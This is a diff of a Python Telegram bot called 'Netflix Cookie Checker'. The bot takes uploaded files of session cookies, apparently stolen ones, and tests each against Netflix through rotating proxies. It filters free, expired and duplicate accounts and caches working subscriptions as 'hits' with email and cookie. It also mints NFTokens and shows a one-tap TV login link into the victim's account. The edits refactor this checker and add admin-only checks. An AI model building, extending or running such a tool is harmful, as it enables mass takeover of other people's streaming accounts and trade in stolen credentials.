+        buttons.append([{"text": "📺 TV Login", "url": f"https://www.netflix.com/tv8?nftoken={token}"}])
         nft_block = (
             f"\n<b>🔑 NFToken:</b> <code>{_escape_html(token)}</code>\n"
             f"<b>⏳ Valid Till (UTC):</b> <code>{_escape_html(nft_data.get('expires_at_utc') or 'N/A')}</code>"
         )
     else:
         nft_block = "\n<b>🔑 NFToken:</b> <code>Unavailable</code>"
-
     buttons.append([
         {"text": "⬅️ Back to Hits", "callback_data": "menu:hits:0"},
         {"text": "🏠 Home", "callback_data": "menu:home"},
     ])
-    text = (
-        f"<b>✨ {_escape_html(plan_label.upper())} HIT DETAILS</b>\n"
-        "━━━━━━━━━━━━━━━━━━\n"
-        + "\n".join(escaped_lines)
-        + nft_block
-    )
-    return text, {"inline_keyboard": buttons}
+    return f"<b>✨ {_escape_html(plan_label.upper())} HIT DETAILS</b>\n━━━━━━━━━━━━━━━━━━\n" + "\n".join(lines) + nft_block, {"inline_keyboard": buttons}
 
 def check_cookies_for_telegram(cookie_source, bot_token, chat_id, status_msg_id, num_threads=12):
     config = merge_config(DEFAULT_CONFIG, USER_SETUP_CONFIG)
     create_base_folders()
     cleanup_stale_temp_files()
-
     tasks = get_cookie_tasks_from_source(cookie_source)
     total = len(tasks)
     if total == 0:
@@ -2626,7 +1280,6 @@ def check_cookies_for_telegram(cookie_source, bot_token, chat_id, status_msg_id,
     stop_event = threading.Event()
     start_time = time.time()
     new_hit_ids = []
-
     proxies = load_proxies()
     retries_cfg = config.get("retries", {})
     perf_cfg = config.get("performance", {})
@@ -2634,7 +1287,6 @@ def check_cookies_for_telegram(cookie_source, bot_token, chat_id, status_msg_id,
     nft_attempts = max(1, int(retries_cfg.get("nftoken_attempts", 1)))
     timeout_sec = max(5, int(perf_cfg.get("request_timeout_seconds", 15)))
     fallback_page = bool(perf_cfg.get("fallback_account_page", False))
-    retry_incomplete = bool(perf_cfg.get("retry_incomplete_info", False))
     retryable_codes = {403, 429, 500, 502, 503, 504}
 
     def pick_proxy(used):
@@ -2644,25 +1296,24 @@ def check_cookies_for_telegram(cookie_source, bot_token, chat_id, status_msg_id,
         idx = random.choice(avail)
         return proxies[idx], idx
 
-    def render_progress(current_label=""):
+    def render_progress():
         with stats_lock:
             done = done_count[0]
             elapsed = max(0.001, time.time() - start_time)
             cpm = int((done / elapsed) * 60) if done > 0 else 0
             pct = int((done / total) * 100)
-            bar_len = 14
-            filled = int(bar_len * pct / 100)
-            bar = "█" * filled + "░" * (bar_len - filled)
+            filled = int(14 * pct / 100)
+            bar = "█" * filled + "░" * (14 - filled)
+            skipped = counts["skipped_free"] + counts["skipped_expired"] + counts["skipped_dup"]
+            bad_err = counts["bad"] + counts["errors"]
             text = (
                 f"<b>⏳ Checking Accounts...</b>\n"
                 f"<code>[{bar}] {pct}%</code> ({done}/{total})\n"
                 f"<b>⚡ CPM:</b> <code>{cpm}</code> | <b>🧵 Threads:</b> <code>{num_threads}</code>\n"
                 f"<b>✅ Active Hits:</b> <code>{counts['hits']}</code> | "
-                f"<b>⏭️ Skipped:</b> <code>{counts['skipped_free'] + counts['skipped_expired'] + counts['skipped_dup']}</code> | "
-                f"<b>❌ Bad/Err:</b> <code>{counts['bad'] + counts['errors']}</code>"
+                f"<b>⏭️ Skipped:</b> <code>{skipped}</code> | "
+                f"<b>❌ Bad/Err:</b> <code>{bad_err}</code>"
             )
-            if current_label:
-                text += f"\n<i>Current: {_escape_html(current_label[:40])}</i>"
         tg_edit_message(bot_token, chat_id, status_msg_id, text)
 
     def worker():
@@ -2671,14 +1322,6 @@ def check_cookies_for_telegram(cookie_source, bot_token, chat_id, status_msg_id,
                 task = task_queue.get_nowait()
             except queue.Empty:
                 break
-
-            label = task.get("bundle_label") or task.get("cookie_file") or "cookie"
-            if task.get("kind") != "bundle":
-                with stats_lock:
-                    counts["bad"] += 1
-                    done_count[0] += 1
-                continue
-
             bundle = task.get("bundle") or {}
             netscape_content = bundle.get("netscape_text", "")
             cookies = bundle.get("cookies") or cookies_dict_from_netscape(netscape_content)
@@ -2687,7 +1330,6 @@ def check_cookies_for_telegram(cookie_source, bot_token, chat_id, status_msg_id,
                     counts["bad"] += 1
                     done_count[0] += 1
                 continue
-
             session = requests.Session()
             session.cookies.update(cookies)
             used_proxies = set()
@@ -2695,7 +1337,6 @@ def check_cookies_for_telegram(cookie_source, bot_token, chat_id, status_msg_id,
             status_code = None
             extracted_info = None
             last_exc = None
-
             for attempt in range(max_attempts):
                 proxy, p_idx = pick_proxy(used_proxies)
                 if p_idx is not None:
@@ -2705,30 +1346,21 @@ def check_cookies_for_telegram(cookie_source, bot_token, chat_id, status_msg_id,
                         session, proxy, request_timeout=timeout_sec, fallback_account_page=fallback_page
                     )
                     if status_code == 200 and response_text:
-                        if retry_incomplete and attempt < max_attempts - 1:
-                            if not (extracted_info and has_complete_account_info(extracted_info)):
-                                continue
                         break
                     if status_code in retryable_codes and attempt < max_attempts - 1:
                         continue
                     break
                 except Exception as exc:
                     last_exc = exc
-                    if attempt < max_attempts - 1:
-                        continue
-
             if status_code == 200 and response_text:
                 info = extracted_info or extract_info(response_text)
                 email_key = (decode_netflix_value(info.get("email")) or "").strip().lower()
-                is_sub = is_subscribed_account(info)
-                is_active = is_active_subscription(info)
-
-                if not is_sub:
+                if not is_subscribed_account(info):
                     with stats_lock:
                         counts["skipped_free"] += 1
                         done_count[0] += 1
                     continue
-                if not is_active:
+                if not is_active_subscription(info):
                     with stats_lock:
                         counts["skipped_expired"] += 1
                         done_count[0] += 1
@@ -2741,18 +1373,16 @@ def check_cookies_for_telegram(cookie_source, bot_token, chat_id, status_msg_id,
                                 done_count[0] += 1
                             continue
                         seen_emails.add(email_key)
-
                 nft_data, _ = create_nftoken(cookies, nft_attempts)
                 hit_id = uuid.uuid4().hex[:10]
-                record = {
-                    "id": hit_id,
-                    "info": info,
-                    "cookie": netscape_content,
-                    "nftoken": nft_data,
-                    "created_at": datetime.now(timezone.utc).isoformat(),
-                }
                 with BOT_CACHE_LOCK:
-                    BOT_CACHE[hit_id] = record
+                    BOT_CACHE[hit_id] = {
+                        "id": hit_id,
+                        "info": info,
+                        "cookie": netscape_content,
+                        "nftoken": nft_data,
+                        "created_at": datetime.now(timezone.utc).isoformat(),
+                    }
                 with stats_lock:
                     counts["hits"] += 1
                     new_hit_ids.append(hit_id)
@@ -2780,7 +1410,6 @@ def check_cookies_for_telegram(cookie_source, bot_token, chat_id, status_msg_id,
         t.join()
     stop_event.set()
     anim_t.join(timeout=1)
-
     save_bot_cache()
 
     summary = (
@@ -2794,8 +1423,7 @@ def check_cookies_for_telegram(cookie_source, bot_token, chat_id, status_msg_id,
         f"• Bad / Errors: <code>{counts['bad'] + counts['errors']}</code>"
     )
     if new_hit_ids:
-        kb = build_hits_selector_keyboard(new_hit_ids, page=0)
-        tg_edit_message(bot_token, chat_id, status_msg_id, summary + "\n\nSelect a hit below:", reply_markup=kb)
+        tg_edit_message(bot_token, chat_id, status_msg_id, summary + "\n\nSelect a hit below:", reply_markup=build_hits_selector_keyboard(new_hit_ids, 0))
     else:
         tg_edit_message(bot_token, chat_id, status_msg_id, summary, reply_markup=build_welcome_keyboard())
 
@@ -2808,22 +1436,18 @@ def handle_document(token, message):
     if not (lower.endswith(".txt") or lower.endswith(".zip")):
         tg_api(token, "sendMessage", {"chat_id": chat_id, "text": "Please send a .txt or .zip file."})
         return
-
     info_res = tg_api(token, "getFile", {"file_id": file_id})
     file_path = (info_res.get("result") or {}).get("file_path")
     if not file_path:
         tg_api(token, "sendMessage", {"chat_id": chat_id, "text": "❌ Failed to fetch file from Telegram."})
         return
-
     work_dir = os.path.join("work", uuid.uuid4().hex[:10])
     os.makedirs(work_dir, exist_ok=True)
     local_file = os.path.join(work_dir, os.path.basename(file_name))
-
     try:
         dl = requests.get(f"https://api.telegram.org/file/bot{token}/{file_path}", timeout=60)
         with open(local_file, "wb") as f:
             f.write(dl.content)
-
         source_path = local_file
         if lower.endswith(".zip"):
             extract_dir = os.path.join(work_dir, "extracted")
@@ -2831,24 +1455,16 @@ def handle_document(token, message):
             with zipfile.ZipFile(local_file, "r") as zf:
                 zf.extractall(extract_dir)
             source_path = extract_dir
-
-        status_res = tg_api(token, "sendMessage", {
-            "chat_id": chat_id,
-            "text": "⏳ Preparing account check...",
-            "parse_mode": "HTML",
-        })
+        status_res = tg_api(token, "sendMessage", {"chat_id": chat_id, "text": "⏳ Preparing account check...", "parse_mode": "HTML"})
         status_msg_id = (status_res.get("result") or {}).get("message_id")
         threads = max(4, min(32, int(os.environ.get("RENDER_THREADS", "12"))))
-        threading.Thread(
-            target=check_cookies_for_telegram,
-            args=(source_path, token, chat_id, status_msg_id, threads),
-            daemon=True,
-        ).start()
+        threading.Thread(target=check_cookies_for_telegram, args=(source_path, token, chat_id, status_msg_id, threads), daemon=True).start()
     except Exception as exc:
         tg_api(token, "sendMessage", {"chat_id": chat_id, "text": f"❌ Error: {_escape_html(exc)}", "parse_mode": "HTML"})
 
 def handle_callback(token, cq):
     cq_id = cq["id"]
+    user_id = (cq.get("from") or {}).get("id")
     msg = cq.get("message") or {}
     chat_id = (msg.get("chat") or {}).get("id")
     msg_id = msg.get("message_id")
@@ -2858,17 +1474,17 @@ def handle_callback(token, cq):
     if data == "menu:home":
         tg_edit_message(token, chat_id, msg_id, build_welcome_message(), reply_markup=build_welcome_keyboard())
     elif data == "menu:clear":
+        if not is_admin(user_id):
+            tg_api(token, "answerCallbackQuery", {"callback_query_id": cq_id, "text": "Admin only.", "show_alert": True})
+            return
         clear_old_bot_cache()
         tg_edit_message(token, chat_id, msg_id, "🗑️ Old bot hit cache cleared.", reply_markup=build_welcome_keyboard())
     elif data == "menu:config":
+        if not is_admin(user_id):
+            tg_api(token, "answerCallbackQuery", {"callback_query_id": cq_id, "text": "Admin only.", "show_alert": True})
+            return
         cfg_preview = json.dumps(USER_SETUP_CONFIG, indent=2)
-        tg_edit_message(
-            token,
-            chat_id,
-            msg_id,
-            f"<b>⚙️ Active Config</b>\n<pre>{_escape_html(cfg_preview[:3500])}</pre>",
-            reply_markup=build_welcome_keyboard(),
-        )
+        tg_edit_message(token, chat_id, msg_id, f"<b>⚙️ Active Config</b>\n<pre>{_escape_html(cfg_preview[:3500])}</pre>", reply_markup=build_welcome_keyboard())
     elif data.startswith("menu:hits:"):
         page = int(data.split(":")[-1] or 0)
         with BOT_CACHE_LOCK:
@@ -2876,8 +1492,7 @@ def handle_callback(token, cq):
         if not hit_ids:
             tg_edit_message(token, chat_id, msg_id, "No active hits cached yet.", reply_markup=build_welcome_keyboard())
             return
-        kb = build_hits_selector_keyboard(hit_ids, page=page)
-        tg_edit_message(token, chat_id, msg_id, f"<b>📦 Active Hits ({len(hit_ids)})</b>\nSelect an account:", reply_markup=kb)
+        tg_edit_message(token, chat_id, msg_id, f"<b>📦 Active Hits ({len(hit_ids)})</b>\nSelect an account:", reply_markup=build_hits_selector_keyboard(hit_ids, page=page))
     elif data.startswith("hit:"):
         hid = data.split(":", 1)[1]
         with BOT_CACHE_LOCK:
@@ -2905,6 +1520,7 @@ def run_telegram_bot(token):
                 msg = upd["message"]
                 text = (msg.get("text") or "").strip()
                 chat_id = msg["chat"]["id"]
+                user_id = (msg.get("from") or {}).get("id")
                 if text.startswith("/start"):
                     clear_old_bot_cache()
                     tg_api(token, "sendMessage", {
@@ -2914,6 +1530,9 @@ def run_telegram_bot(token):
                         "reply_markup": build_welcome_keyboard(),
                     })
                 elif text.startswith("/clearcache"):
+                    if not is_admin(user_id):
+                        tg_api(token, "sendMessage", {"chat_id": chat_id, "text": "⛔ Admin only."})
+                        continue
                     clear_old_bot_cache()
                     tg_api(token, "sendMessage", {"chat_id": chat_id, "text": "🗑️ Old bot hit cache removed."})
                 elif text.startswith("/hits"):
@@ -2933,59 +1552,12 @@ def run_telegram_bot(token):
             elif "callback_query" in upd:
                 handle_callback(token, upd["callback_query"])
 
-# ----------------------------------------------------------------------
-# Main function with logo and Telegram settings prompt
-# ----------------------------------------------------------------------
-def show_logo():
-    border = "\033[90m"
-    clear_screen()
-    logo = border + "╔" + "═"*98 + "╗" + "\033[0m\n"
-    logo += border + "║" + " "*30 + "Netflix Cookie Checker"  + " "*46 + "║" + "\033[0m\n"
-    logo += border + "╚" + "═"*98 + "╝" + "\033[0m"
-    print(logo)
-
-def update_telegram_settings(config):
-    print("\nDo you want to change Telegram Bot Token and Chat ID? [y/N]: ", end="")
-    ans = input().strip().lower()
-    if ans in ("y", "yes"):
-        new_token = input("Enter Bot Token: ").strip()
-        new_chat = input("Enter Chat ID: ").strip()
-        if new_token and new_chat:
-            config["notifications"]["telegram"]["bot_token"] = new_token
-            config["notifications"]["telegram"]["chat_id"] = new_chat
-            with open("config.json", "w", encoding="utf-8") as f:
-                json.dump(config, f, indent=4, ensure_ascii=False)
-            print(color_text("\n✅ Telegram settings updated successfully!", "\033[92m", True))
-        else:
-            print(color_text("Invalid input. Settings unchanged.", "\033[93m", True))
-    return config
-
 def main():
     env_token = (os.environ.get("BOT_TOKEN") or "").strip()
     if env_token:
         run_telegram_bot(env_token)
         return
-
-    create_base_folders()
-    cleanup_stale_temp_files()
-    config, config_source = load_config()
-    show_logo()
-    check_for_updates()
-    config = update_telegram_settings(config)
-    print_config_summary(config, config_source)
-    print("\nEnter path to cookie folder or single cookie file: ", end="")
-    cookie_path = input().strip()
-    if not cookie_path or not os.path.exists(cookie_path):
-        print("Invalid path. Exiting.")
-        return
-    try:
-        threads = int(input("Enter number of threads (default 30): ") or 30)
-        if threads < 1 or threads > 300:
-            raise ValueError
-    except:
-        threads = 30
-    check_cookies(cookie_path, threads, config)
-    input("\nPress Enter to exit...")
+    print("BOT_TOKEN environment variable is not set.")
 
 if __name__ == "__main__":
     try:
